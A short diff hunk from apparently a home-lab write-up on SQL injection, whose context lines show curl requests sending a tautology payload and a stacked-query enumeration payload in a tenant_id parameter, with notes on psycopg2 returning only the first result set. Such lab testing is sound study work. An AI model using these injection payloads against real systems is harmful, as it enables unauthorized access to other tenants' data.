@@ -71,7 +71,6 @@ If any part of the condition is TRUE - include that row.
 curl -G --data-urlencode "tenant_id=' OR '1'='1" http://compute.home.lab:5000/documents | jq'
 
 # Attempted enumeration
-
 ## Psycopg2's default behavior is to return only the first result set. Some of these were multi-statement payloads and the second statement will not have it's results printed to stdout
 ## There is no way to change the settings of psycopg2 to return multiple result sets.
 curl -G --data-urlencode "tenant_id=acme'; SELECT version();" http://compute.home.lab:5000/documents?tenant_id=acme
